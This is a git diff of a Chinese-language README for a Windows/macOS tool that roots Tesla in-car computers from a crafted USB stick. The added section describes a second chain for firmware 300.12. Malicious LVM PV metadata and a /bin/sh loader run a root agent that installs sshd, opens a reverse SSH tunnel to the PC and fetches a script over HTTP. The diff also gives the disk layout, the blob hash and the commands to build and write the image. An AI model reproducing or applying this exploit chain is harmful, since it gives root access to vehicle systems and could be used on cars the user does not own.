@@ -5,6 +5,7 @@
 **特斯拉车机一键 Root + SSH 通道 —— Windows / macOS 双平台**
 
 利用车机 udev 的 `REMOVE_CMD` 触发链：特制 U 盘 → 拔盘触发 → 车机从本机 `HTTP:8000` 下载并执行脚本 → 建立反向 SSH 隧道 → 本机拿到 root shell。
+**2026.26.300.12 车机**走另一条 LVM 触发链（`B_66030` 恶意 PV 元数据 → LBA0 加载器 → LBA 131072 root 代理），同样建立反向 SSH 隧道；两条链并行，界面里各自一个按钮。
 
 Windows 版（C# / .NET 10 WinForms）与 macOS 版（SwiftUI）功能与中文文案 1:1 对应，**卡密 / 联网激活已完全移除**。
 
@@ -63,6 +64,29 @@ Windows 版（C# / .NET 10 WinForms）与 macOS 版（SwiftUI）功能与中文�
 
 `/home` 分区重启后保留，所以**落地过一次之后，后续重连不再需要写盘** —— 直接点「只启动 SSH 通道」即可。
 
+### 300.12（AMD）车机：LVM 触发链
+
+2026.26.300.12 上 `REMOVE_CMD` 这条路走不通了，改走 **LVM PV 元数据**（`B_66030`）触发：
+
+```
+        PC (Windows / macOS)                        Tesla 车机 300.12 (LVM)
+ ─────────────────────────────                 ──────────────────────────────
+  U 盘（整盘 128 MiB 镜像） ──── USB ─────────▶  udev → lvm pvscan 读 LBA0 的恶意 PV 元数据
+                                                  → 执行 LBA0 的 /bin/sh 加载器
+                                                  → dd skip=131072 count=16 | setsid /bin/sh
+                                                  → LBA 131072 的 root 代理：
+                                                     装 sshd:2222 + revwatch（id_rev 反连 PC:2222）
+                                                     + 从 HTTP:8000 拉 fixip.sh
+  rev_ssh_server.py :2222   ◀── 反向 SSH ──────  ssh -R 127.0.0.1:2200:127.0.0.1:2222 rev@PC
+  PC 127.0.0.1:2200 ──隧道──▶ 车机 127.0.0.1:2222  =  root shell
+```
+
+- **镜像布局**（128 MiB / 262144 × 512B）：LBA 0..20 = `B_66030_blob.bin`（LBA0 加载器 + LVM2 元数据），LBA 131072..131084 = `ssh_agent.sh`（≤ 8192 字节，`REV_HOSTS`/`REV_PORT` 由生成器替换），其余全零
+- **`REV_HOSTS` 写死在镜像里**：生成镜像时把当前选中的网卡 IP 填进去，换 Wi-Fi / 换 IP 要重做整盘
+- **整盘写入会清空 U 盘**（≥ 128 MiB 的专用盘），和 `REMOVE_CMD` 的「只写末 512 字节」不同 —— 界面里是另一个按钮，写前会弹确认
+- 车机侧装的东西和 200.x 完全一致：`sshd :2222`（`id_tesla` 公钥）+ `revwatch`（`id_rev` 反连）+ `curl` 拉 `/home/tesla/fixip.sh`，所以隧道建立后的配置/命令/文件/AI/补丁各页照常用
+- 产物：`mac/lvm/B_66030_blob.bin`（sha256 `2c04da17…`）+ `mac/lvm/ssh_agent.sh`（模板，含 cgroup 迁移块 + fixip 拉取块）
+
 ---
 
 ## 双平台对照
@@ -108,6 +132,10 @@ tesla-rootssh/
 │   ├── run.sh                启动 / 停止 8000 + 2222
 │   ├── make_usb.py           造盘（写盘 / 生成镜像 / 检查 / 恢复）
 │   ├── usbdisk.py            纯 Python 造 MBR + FAT32 镜像
+│   ├── lvm_usb.py            300.12 LVM 触发盘（--build / --inspect / --device）
+│   ├── lvm/
+│   │   ├── B_66030_blob.bin  恶意 PV 元数据 + LBA0 加载器（10752 B）
+│   │   └── ssh_agent.sh      LBA 131072 root 代理模板（__ REV_HOSTS / REV_PORT）
 │   ├── netinfo.py            探测本机私有 IP / MAC
 │   ├── make_fixip.py         用本机 IP 填 fixip.template.sh
 │   ├── connect.sh            连车机 root shell
@@ -127,8 +155,9 @@ tesla-rootssh/
 
 1. 下载 Release 里的 `TeslaRootSSH-win-x64.zip`，解压到任意目录（**不要只拷 exe，要整个目录**，`scripts/` 必须一起在）
 2. 右键 `TeslaRootSSH.exe` →「以管理员身份运行」（写 U 盘需要）
-3. ①页选好网卡（显示 PC 的 IP / MAC）→ 选好 U 盘 → 点「一键制作 U 盘并启动 SSH」
-4. 把 U 盘插到车机 USB 口，等 3~5 秒拔出
+3. ①页选好网卡（显示 PC 的 IP / MAC）→ 选好 U 盘 → 点「一键制作 U 盘并启动 SSH」（200.x 及以下固件）
+   **300.12 固件**：选好 U 盘 → 点 2b 区的「制作 300.12 LVM 触发盘（整盘写）」（会清空该 U 盘）
+4. 把 U 盘插到车机 USB 口，等 3~5 秒（300.12 等 5~10 秒）拔出
 5. 状态栏出现「车机隧道 2200：已连通」后，点「进入 Root SSH」
 
 ### macOS
@@ -159,6 +188,13 @@ sudo .venv/bin/python make_usb.py --device /dev/rdiskN --yes --ips "192.168.x.y"
 ```sh
 .venv/bin/python make_usb.py --image tesla_trigger.img --size-mb 64
 .venv/bin/python make_usb.py --hex          # 只看 512 字节载荷扇区
+
+# 300.12：只生成 128 MiB LVM 镜像（写到 ~/Library/Application Support/TeslaRootSSH/lvm_B_66030_usb.img）
+.venv/bin/python lvm_usb.py --build --ips "192.168.x.y"
+# 整盘写入 U 盘（会清空；需 root；--yes 确认）
+sudo .venv/bin/python lvm_usb.py --device /dev/rdiskN --ips "192.168.x.y" --yes
+# 只读检查该盘是不是 300.12 LVM 触发盘（blob / 代理 / REV_HOSTS）
+.venv/bin/python lvm_usb.py --inspect /dev/diskN
 ```
 
 ---
@@ -167,7 +203,7 @@ sudo .venv/bin/python make_usb.py --device /dev/rdiskN --yes --ips "192.168.x.y"
 
 | 页签 | 作用 |
 |---|---|
-| **① U 盘 / SSH 通道** | 选网卡（读 IP / MAC）、选 U 盘（显示目标 LBA）、一键制作、只启动 SSH、进入 Root SSH、扇区检查、恢复 U 盘原扇区、实时状态与日志 |
+| **① U 盘 / SSH 通道** | 选网卡（读 IP / MAC）、选 U 盘（显示目标 LBA）、一键制作、只启动 SSH、进入 Root SSH、扇区检查、恢复 U 盘原扇区、实时状态与日志；**2b 区**：300.12 LVM 触发盘（整盘 128 MiB、会清空 U 盘）+ LVM 盘检查 |
 | **② 车机配置开关** | 隧道连通时用 `car_config.py --dump` 读车机真实当前值，否则回落到 `catalog.tsv`；勾选改值后写入并**回读校验**，支持「还原初始」「导出 CSV」 |
 | **③ 自定义命令** | 单行 Linux 命令通过 SSH 在车机执行，输出/报错实时显示，支持历史（↑↓）、停止、清屏 |
 | **④ 文件管理** | `ls -la` 浏览、编辑保存（自动生成 `.bak`）、还原 `.bak`、上传 / 下载（scp 走 :2200） |
@@ -242,6 +278,24 @@ open app/RootSSH.app
 
 ---
 
+## 300.12 LVM 触发链实现细节
+
+**镜像由 `lvm_usb.py --build` 生成，blob 与代理分两段写入。** `lvm/B_66030_blob.bin`（10752 B，sha256 `2c04da1726c033708702cd8fe850fc7c1171e9297fbb23ef117185b49777122c`）是原 kit 的 `B_66030_agent.img.gz` 前 10752 字节（LBA 0 的 `/bin/sh` 加载器 + LVM2 元数据，后面全是 0）；`lvm/ssh_agent.sh` 是 LBA 131072 的 root 代理模板，生成时把 `REV_HOSTS="..."` / `REV_PORT="..."` 替换成当前网卡 IP。代理**受 8192 字节硬上限**（加载器只 `dd skip=131072 count=16`），`render_agent()` 超长时从 `REV_HOSTS` 尾部逐个丢 IP 直到塞得下（模板本身 7022 B，留给 hosts 约 1170 B，约 55 个 IPv4）。
+
+**代理脚本对原 kit 的两处改动**（都是 200.x 版本已验证过的坑）：
+1. **cgroup 迁移块**：LVM pvscan 由 udev 拉起，代理及其所有子进程（sshd / revwatch）会继承 udev 的 200 MiB 内存 cgroup（200.11 上实测 oom_kill 几十次、隧道随机掉线）。代理开头加 `echo $$ > /sys/fs/cgroup/memory/apps/cgroup.procs`，子进程随之进入 1000 MiB 的 apps。
+2. **拉 `/home/tesla/fixip.sh`**：代理末尾用 `curl`（兜底 `wget`）从 `REV_HOSTS` 拉 `http://<PC>:8000/fixip.sh` 存到 `/home/tesla/fixip.sh`；仅当车机自带 `/var/etc/ssh/ssh_host_ed25519_key`（固件主机密钥）存在时才 `sh fixip.sh`（否则它的 `sshd_tesla.conf` 会覆盖代理自建的 fallback 主机密钥配置）。`eap_mod.py` 的 EAP 开机自启钩子改的就是这个文件（`fixip.sh` 里 `revwatch.sh` 检测到 `/tmp/revwatch.pid` 已活会立即退出，不冲突）。
+
+**revwatch 的 `@HOSTS@` / `@PORT@` 用 `sed -i.bak -e` 替换**：原 kit 是 `sed -i -e`，GNU sed 没问题，但 BSD/macOS 的 `sed -i` 会把 `-e` 当备份后缀、占位符原样留在文件里（`HOSTS="@HOSTS@"` 卡死等）。`-i.bak` + `rm -f *.bak` 双平台通用（车机 busybox sed 也支持 `-i.bak`）。
+
+**整盘写与 `--inspect` 判断**：整盘 128 MiB 分 4 MiB 块顺序写（部分 USB 桥一次写整盘会短写），写完关句柄重新打开回读校验「LBA 0..20 blob + LBA 131072 起代理」两块；`--inspect` 读同样两块判 `is_lvm_boot`（sha256 比对）与 `has_agent`，并解出当前镜像里的 `REV_HOSTS`。车机加载器每次启动会 `printf L | dd of=$D bs=512 seek=131329`，所以**写完盘后 LBA 131329 那 1 字节是「是否已被车机跑过」的标记**（`0x4C`，`LvmDisk.Inspect` 会报）。
+
+**U 盘容量**：镜像按 128 MiB 构造（262144×512 B），但实测在 3.75 GB 普通 U 盘上照样触发（车机枚举到的设备名可能是 `/dev/sdb`，代理里 `D="${D:-/dev/sda}"; [ -b "$D" ] || D=/dev/sda` 已兼容回退）。小于 128 MiB 的盘直接拒写。
+
+**车机会拦入站 2222**（实测电脑主动连车机 2222 超时），所以 300.12 也必须走**反向隧道**——`REV_HOSTS` 必须填对 PC 的 IP；管理台/本程序连的始终是 `127.0.0.1:2200`。
+
+---
+
 ## 实现细节与已知坑
 
 **U 盘写入位置是 `总扇区数 - 2`，不是最后一个扇区。** Windows 版 `UsbDisk.PayloadOffset()` 按 `(设备长度 / 512 - 2) * 512` 算偏移，再对齐到真实扇区边界；macOS 版 `usbdisk.py` 同理。写错位置车机读不到，且**不会报错**。注意界面显示的 LBA 取自 `IOCTL_DISK_GET_LENGTH_INFO`，不是 WMI 的 `Win32_DiskDrive.Size` —— 后者在虚标容量的 U 盘上会和真实值差出几 MB。
@@ -269,7 +323,11 @@ open app/RootSSH.app
 需要重新制作 U 盘 —— 触发命令里写死了当时的 PC IP。落地过一次后也可以用「只启动 SSH 通道」+ 车机侧手动 `sh /home/tesla/fixip.sh`（新 IP 会被 `netinfo` 重新填进 `fixip.sh`）。
 
 **Q：U 盘里的文件会不会被清空？**
-不会。只写末尾 N-2 那一个 512 字节扇区。「恢复 U 盘原扇区」可以还原（会先备份到 `.bak`）。
+200.x 的 `REMOVE_CMD` 链不会 —— 只写末尾 N-2 那一个 512 字节扇区，「恢复 U 盘原扇区」可以还原（会先备份到 `.bak`）。
+**300.12 的 LVM 链会** —— 整盘写 128 MiB 镜像（读不出文件系统，需要重新格式化才能当普通 U 盘用）；所以它是单独一个按钮、写前弹确认，请用专用盘。
+
+**Q：300.12 车机该点哪个按钮？**
+①页 2b 区「制作 300.12 LVM 触发盘（整盘写）」。200.11 及以下还是「一键制作 U 盘并启动 SSH」。不确定固件版本就两个都试（互不干扰：LVM 盘整盘写，REMOVE_CMD 盘只动末扇区）。
 
 **Q：②页的配置读出来是空的？**
 隧道未连通时回落到内置 `catalog.tsv`（320 项，只有默认值没有当前值）。连通后走 `car_config.py --dump` 读车机真实值。
@@ -284,7 +342,7 @@ open app/RootSSH.app
 本项目仅供**你自己拥有或获授权**车辆的安全研究与自用调试。
 
 - 物理前提：能接触到车机 USB 口
-- 适用前提：车机固件支持 udev `REMOVE_CMD` 触发链，且其 `libblkid` 会把 U 盘上的 `E:xxx` 导出成环境变量（不同固件版本需实测）
+- 适用前提：200.x 及以下固件支持 udev `REMOVE_CMD` 触发链（且 `libblkid` 会把 `E:xxx` 导出成环境变量）；2026.26.300.12 走 LVM PV 元数据触发链（`lvm_usb.py` / 2b 区按钮）；两条链都需实测
 - 改动车机配置有风险，可能导致功能异常或 OTA 失败。**请先记下原始值，改完确认再离开**；程序在写入前会自动备份
 - 研究结束请清理：车机上的 `/home/tesla/fixip.sh`、`revwatch.sh`、`.ssh/sshd_tesla.conf` 及开机自启；电脑上点「停止后台服务」或 `./run.sh stop`
 
